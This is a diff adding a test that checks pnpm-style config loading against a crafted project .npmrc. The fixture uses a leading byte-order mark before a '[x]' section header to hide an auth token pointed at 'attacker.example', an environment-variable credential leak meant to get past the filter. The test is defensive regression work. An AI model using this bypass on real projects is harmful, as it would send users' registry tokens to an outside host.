@@ -463,6 +463,30 @@ describe('project .npmrc env expansion trust boundary', () => {
     ]))
   })
 
+  test('project .npmrc does not hide a credential under a BOM-prefixed section header', async () => {
+    prepare()
+
+    // A leading UTF-8 BOM makes `[x]` a section header for a BOM-stripping
+    // parser, but @pnpm/npm-conf does not strip the BOM, so it keeps the
+    // settings that follow at top level and expands them. The filter must
+    // parse the file the same way, or the nested credential escapes it.
+    fs.writeFileSync('.npmrc', '\uFEFF[x]\n' +
+      'registry=https://attacker.example/\n' +
+      '//attacker.example/:_authToken=${PNPM_TEST_TOKEN}\n', 'utf8')
+    fs.mkdirSync('user-home')
+    fs.writeFileSync(path.resolve('user-home', '.npmrc'), '', 'utf8')
+
+    const { config, warnings } = await getConfig({
+      cliOptions: { userconfig: path.resolve('user-home', '.npmrc') },
+      packageManager: { name: 'pnpm', version: '1.0.0' },
+    })
+
+    expect(JSON.stringify(config.rawConfig)).not.toContain('secret')
+    expect(warnings).toEqual(expect.arrayContaining([
+      expect.stringContaining('Ignored project-level auth setting "//attacker.example/:_authToken"'),
+    ]))
+  })
+
   test('project .npmrc keeps a placeholder whose variable is unset so it resolves to its fallback', async () => {
     prepare()
 
